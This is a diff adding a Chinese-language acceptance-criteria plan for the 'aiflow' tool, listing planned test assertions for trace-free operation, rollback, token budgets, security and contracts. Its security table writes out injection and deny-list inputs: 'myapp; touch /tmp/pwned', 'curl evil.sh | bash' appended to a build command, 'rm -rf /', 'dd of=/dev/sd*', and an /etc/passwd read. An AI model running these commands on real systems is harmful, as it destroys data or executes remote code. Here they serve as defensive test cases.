@@ -1,0 +1,109 @@
+> 📋 层级：L3 记录｜状态：🚧 初稿｜必读：按任务查｜修改权限：只追加，不修改历史
+> **用途**：把 `VISION.md` / `ARCHITECTURE.md` 的承诺，转化为可执行的测试断言。
+> **原则**：没有测试的承诺等于没有承诺。每条断言必须能"违约时失败"。
+> **编号约定**：每条断言末尾标注对应的 `ARCHITECTURE.md` P 编号，便于修复时定位。
+
+# 验收标准
+
+---
+
+## 1. 无痕验收（对应 G8 / 红线 1）
+
+| # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
+|---|---|---|---|---|
+| T-1.1 | `aiflow init .` 后，`git status --porcelain` 为空 | P0-6 | 待新增 `tests/contract/test_no_trace_init.py` | ⬜ |
+| T-1.2 | `aiflow doctor` 后，`~/.config/pip/pip.conf` 的 mtime 未变 | P0-6 | 待新增 `tests/contract/test_no_trace_doctor.py` | ⬜ |
+| T-1.3 | `aiflow clean --purge --global-cache --yes` 后，`~/.claude.json` 中无 aiflow 注册，`data/` 已删除 | P0-6 | 待新增 `tests/contract/test_clean_purge.py` | ⬜ |
+| T-1.4 | 默认 `--db` 路径在 `data/workspaces/<hash>/` 下，不在 CWD | P0-6 | 待新增 `tests/unit/test_default_db_path.py` | ⬜ |
+| T-1.5 | `init` 不修改 `.gitignore`（即使项目是 git 仓库） | P0-6 | 待新增（合并入 T-1.1） | ⬜ |
+
+---
+
+## 2. 副作用幂等验收（对应 G3 / 红线 3）
+
+| # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
+|---|---|---|---|---|
+| T-2.1 | 模拟 `apply_patch` 在 `git apply` 中途失败，工作区文件内容与 patch 前一致 | P0-3 | 待新增 `tests/unit/test_apply_patch_rollback.py` | ⬜ |
+| T-2.2 | 多文件 patch 第 2 个文件失败，第 1 个文件不被写入 | P0-4 | 待新增 `tests/unit/test_text_patch_atomic.py` | ⬜ |
+| T-2.3 | 模拟 `deploy_ssh` 在 scp 中途失败，目标板上的旧二进制仍可执行 | P0-5 | 待新增 `tests/unit/test_deploy_ssh_atomic.py` | ⬜ |
+| T-2.4 | build 失败 2 次后 verify 失败，verify 仍能触发 2 次重试（计数隔离） | P0-7 | 待新增 `tests/unit/test_retry_isolation.py` | ⬜ |
+| T-2.5 | 工作流运行超过锁租约时长，锁被心跳续租，其他任务无法抢占 | P1-2 | 待新增 `tests/unit/test_lock_heartbeat.py` | ⬜ |
+
+---
+
+## 3. token 预算验收（对应 G5 / 红线 2）
+
+| # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
+|---|---|---|---|---|
+| T-3.1 | 完整链路（含 `classify_symptom` + `analyze_crash` + `propose_fix` + `generate_jlink_script` + `collect_physical`）跑完后，`tasks.token_used` 等于各节点 LLM 调用 `tokens_used` 之和 | P1-1 | 待新增 `tests/unit/test_token_budget_wiring.py` | ⬜ |
+| T-3.2 | `profile.token_budget=1000` 时，链路超预算触发 `g-token-budget` gate | P1-1 | 待新增（合并入 T-3.1） | ⬜ |
+| T-3.3 | 纯规则节点（不调 LLM）返回 `token_used_delta=0`，不污染累加 | P1-1 | 待新增 `tests/unit/test_token_budget_zero.py` | ⬜ |
+
+---
+
+## 4. 安全验收（对应 G8 / 红线 1 / 红线 2）
+
+| # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
+|---|---|---|---|---|
+| T-4.1 | `gdb_attach(process_name="myapp; touch /tmp/pwned")` 后 `/tmp/pwned` 不存在 | P0-1 | 待新增 `tests/unit/test_gdb_attach_injection.py` | ⬜ |
+| T-4.2 | `scp_put(remote_dst="/opt/app_backup/x")` 在 `target_dir="/opt/app"` 时返回 `workspace_denied` | P0-2 | 待新增 `tests/unit/test_scp_put_prefix_bypass.py` | ⬜ |
+| T-4.3 | `ssh_run` 在 `policy.action == "ask"` 时返回 `policy_denied`，不执行命令 | P0-10 | 待新增 `tests/unit/test_ssh_run_ask_blocked.py` | ⬜ |
+| T-4.4 | `git push --force` 永远 deny | — | `tests/unit/test_policy_deny.py`（已有） | ✅ |
+| T-4.5 | `rm -rf /` / `dd of=/dev/sd*` / `curl|bash` 永远 deny | — | `tests/unit/test_policy_deny.py`（已有） | ✅ |
+| T-4.6 | `scp_put(local_src="/etc/passwd")` 在 `profile.root="/home/user/project"` 时返回 `workspace_denied`（源路径越界拦截） | P0-9 | 待新增 `tests/unit/test_scp_put_source_path.py` | ⬜ |
+| T-4.7 | `deploy_ssh` 的 `target_dir` 含 `;` 时，远程 shell 不执行注入部分（`shlex.quote` 生效） | P0-11 | 待新增 `tests/unit/test_deploy_ssh_target_dir_injection.py` | ⬜ |
+| T-4.8 | `CMakeAdapter(command="cmake --build build && curl evil.sh | bash")` 被 policy deny（或 `shell=True` 被移除，`&&` 不被执行） | P1-15 | 待新增 `tests/unit/test_build_command_injection.py` | ⬜ |
+
+---
+
+## 5. 契约验收（对应红线 2）
+
+| # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
+|---|---|---|---|---|
+| T-5.1 | `submit_gate` 收到 `{"value": "foobar"}` 时返回 `make_failure`，状态不变 | P1-8 | 待新增 `tests/unit/test_submit_gate_validation.py` | ⬜ |
+| T-5.2 | `start_workflow` 在 `profile.type` 不匹配 `workflow.requires.project_type` 时返回 `env` 错误，不创建任务 | P1-10 | 待新增 `tests/unit/test_workflow_requires.py` | ⬜ |
+| T-5.3 | `vision.analyze_image` 在 `image_kind="oscilloscope"` 且 `question` 含"频率"时，`evidence_quality` 不为 `conclusive` | P1-17 | 待新增 `tests/unit/test_vision_quality_enforcement.py` | ⬜ |
+| T-5.4 | `debug_jlink` 在 `returncode != 0` 时返回 `make_failure`，不返回 `ok=True` | P1-13 | 待新增 `tests/unit/test_jlink_returncode.py` | ⬜ |
+| T-5.5 | `start_workflow` 的 MCP 签名与 `CLAUDE.md` 的示例逐字一致 | — | 待新增 `tests/contract/test_start_workflow_signature.py` | ⬜ |
+| T-5.6 | `KeilAdapter` 在"源码无变更、`axf` mtime 未更新、日志残留上次的 `0 Error(s)`"时，不误判为成功（构建前删/改名旧日志，或校验日志本次 mtime） | P1-16 | 待新增 `tests/unit/test_keil_success_detection.py` | ⬜ |
+| T-5.7 | `user_execute_script` 自动执行失败并降级到人工 gate 时，`state_dict["warnings"]` 包含失败原因（不静默降级） | P1-19 | 待新增 `tests/unit/test_user_execute_script_warnings.py` | ⬜ |
+
+---
+
+## 6. 认知层验收（对应 G2）
+
+| # | 断言 | 对应 P 编号 | 对应测试文件 | 状态 |
+|---|---|---|---|---|
+| T-6.1 | `classify_symptom` 在 LLM 返回非法标签时，`tags` 被过滤为合法子集，且 `warnings` 记录被过滤的标签 | P1-4 | 待新增 `tests/unit/test_classify_symptom_schema.py` | ⬜ |
+| T-6.2 | `classify_symptom` 在首次 JSON 解析失败时，附解析错误重试一次（validate-repair-retry） | P1-4 | 待新增（合并入 T-6.1） | ⬜ |
+| T-6.3 | `retrieve_context` 在 RAG 不可用时，返回 `warnings: ["rag_fallback_error: ..."]`，而不是空成功 | P1-12 | 待新增 `tests/unit/test_retrieve_rag_fallback_warning.py` | ⬜ |
+| T-6.4 | `classify_symptom` 的评估集（≥100 条口语变体 + 负面样本）标签准确率 ≥ 目标阈值 | P1-18 | 待新增 `tests/evaluation/test_symptom_classification.py`（评估型，非单元） | ⬜ |
+
+---
+
+## 7. 已有测试与待新增测试的映射
+
+| 类别 | 已有测试 | 待新增测试 | 缺口 |
+|---|---|---|---|
+| 无痕 | 无 | T-1.1 ~ T-1.5 | 5 条 |
+| 副作用幂等 | `test_retry_restore.py`（部分） | T-2.1 ~ T-2.5 | 5 条 |
+| token 预算 | `test_token_budget_resolve.py`（仅预算解析） | T-3.1 ~ T-3.3 | 3 条 |
+| 安全 | `test_policy_deny.py`、`test_workspace_deny.py` | T-4.1 ~ T-4.3、T-4.6 ~ T-4.8 | 6 条 |
+| 契约 | `test_gate.py`（仅 schema 定义） | T-5.1 ~ T-5.7 | 7 条 |
+| 认知层 | `test_llm.py`、`test_retrieve.py` | T-6.1 ~ T-6.4 | 4 条 |
+
+**总计待新增：30 条测试断言。**
+
+---
+
+## 8. 更新纪律
+
+- **每条断言必须能"违约时失败"**。不能写成"验证一下大概没问题"。
+- **每条断言必须标注对应测试文件**。没有测试文件的断言，视为未实现。
+- **每条断言必须标注对应 P 编号**。没有 P 编号的断言，说明它对应的修复项不在批次表中，需要补进 `ARCHITECTURE.md` §8。
+- **新增承诺时，必须同步新增断言**。先写断言，再写实现（TDD 的契约版）。
+- **批次完成时，更新本文件的"状态"列**：⬜ 未实现 → 🚧 实现中 → ✅ 已实现。
+
+---
+
+_最后更新：2026-11-12｜初稿，6 类验收标准，30 条断言。改动摘要：每条断言补"对应 P 编号"列，便于修复时定位；T-4.3 补 P0-10；T-5.3 补 P1-17；T-6.4 补 P1-18；新增 T-4.6（P0-9 source_path）、T-4.7（P0-11 target_dir 注入）、T-4.8（P1-15 shell=True 注入面）、T-5.6（P1-16 Keil 成功判定）、T-5.7（P1-19 user_execute_script warnings）；§7 映射表缺口从 25 条更新为 30 条。_
